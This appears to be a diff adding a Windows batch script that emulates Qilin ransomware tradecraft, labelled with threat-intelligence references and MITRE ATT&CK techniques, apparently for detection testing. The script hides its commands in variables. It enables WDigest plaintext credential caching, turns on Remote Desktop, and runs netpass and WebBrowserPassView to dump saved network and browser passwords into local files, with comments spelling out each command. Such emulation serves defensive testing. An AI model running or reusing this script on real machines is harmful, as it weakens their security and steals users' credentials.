@@ -1,0 +1,64 @@
+:: CTI References
+:: https://blog.talosintelligence.com/uncovering-qilin-attack-methods-exposed-through-multiple-cases/
+:: https://sed-cms.broadcom.com/sites/default/files/2026-01/RWN-2026-WP100_1.pdf
+
+:: MITRE ATT&CK Techniques
+:: T1027.010 Obfuscated Files or Information: Command Obfuscation
+:: T1059.003 Command and Scripting Interpreter: Windows Command Shell
+:: T1112 Modify Registry
+:: T1074.001 Data Staged Local Data Staging
+:: T1555.003 Credentials from Password Stores: Credentials from Web Browsers
+:: T1555 Credentials from Password Stores
+
+@echo off
+mode con: cols=50 lines=30
+color A
+cls
+title Obscurus
+
+set BACKSLASHVAR=\
+set FORWARDSLASHVAR=/
+set EXTENSIONEXE=.exe
+set EXTENSIONTXT=.txt
+set PASSTEXTVAR=pass
+set REGKEYPLACEHOLDER1=HKLM%BACKSLASHVAR%SYSTEM%BACKSLASHVAR%CurrentControlSet%BACKSLASHVAR%Control%BACKSLASHVAR%SecurityProviders%BACKSLASHVAR%WDigest
+set REGKEYPLACEHOLDER2=HKLM%BACKSLASHVAR%SYSTEM%BACKSLASHVAR%CurrentControlSet%BACKSLASHVAR%Control%BACKSLASHVAR%Terminal Server
+set REGVALPLACEHOLDER1=UseLogonCredential
+set REGVALPLACEHOLDER2=fDenyTSConnections
+set REGTYPEPLACEHOLDER=REG_DWORD
+set REGADDCOMMAND=reg add
+set CDCOMMAND=cd
+set STARTCOMMAND=start
+set NETPASSBINARY=net%PASSTEXTVAR%%EXTENSIONEXE%
+set WEBBROWSERPASSBINARY=WebBrowser%PASSTEXTVAR%View%EXTENSIONEXE%
+set MKDIRCOMMAND=md
+set DELCOMMAND=del
+set CFGWILDCARD=*.cfg
+set LOGGINGDIR=!logging
+set LOGGINGSUBDIR=hashes
+set STEXTARG=%FORWARDSLASHVAR%stext
+set NETPASSOUTPUT=n%EXTENSIONTXT%
+set WEBPASSVIEWOUTPUT=w%EXTENSIONTXT%
+set FFLAGVAR=%FORWARDSLASHVAR%f
+set VFLAGVAR=%FORWARDSLASHVAR%v
+set DFLAGVAR=%FORWARDSLASHVAR%d
+set TFLAGVAR=%FORWARDSLASHVAR%t
+
+:: reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /f /d 1
+%REGADDCOMMAND% %REGKEYPLACEHOLDER1% %VFLAGVAR% %REGVALPLACEHOLDER1% %TFLAGVAR% %REGTYPEPLACEHOLDER% %FFLAGVAR% %DFLAGVAR% 1
+:: reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD / d 0 /f
+%REGADDCOMMAND% "%REGKEYPLACEHOLDER2%" %VFLAGVAR% %REGVALPLACEHOLDER2% %TFLAGVAR% %REGTYPEPLACEHOLDER% %FFLAGVAR% %DFLAGVAR% 0
+
+:: cd /d %~dp0
+%CDCOMMAND% %DFLAGVAR% %~dp0
+
+:: md !logging
+%MKDIRCOMMAND% %LOGGINGDIR%
+:: md !logging\hashes
+%MKDIRCOMMAND% %LOGGINGDIR%%BACKSLASHVAR%%LOGGINGSUBDIR%
+
+:: start netpass.exe /stext !logging\hashes\n.txt
+%STARTCOMMAND% %NETPASSBINARY% %STEXTARG% %LOGGINGDIR%%BACKSLASHVAR%%LOGGINGSUBDIR%%BACKSLASHVAR%%NETPASSOUTPUT%
+
+:: start WebBrowserPassView.exe /stext !logging\hashes\w.txt
+%STARTCOMMAND% %WEBBROWSERPASSBINARY% %STEXTARG% %LOGGINGDIR%%BACKSLASHVAR%%LOGGINGSUBDIR%%BACKSLASHVAR%%WEBPASSVIEWOUTPUT%
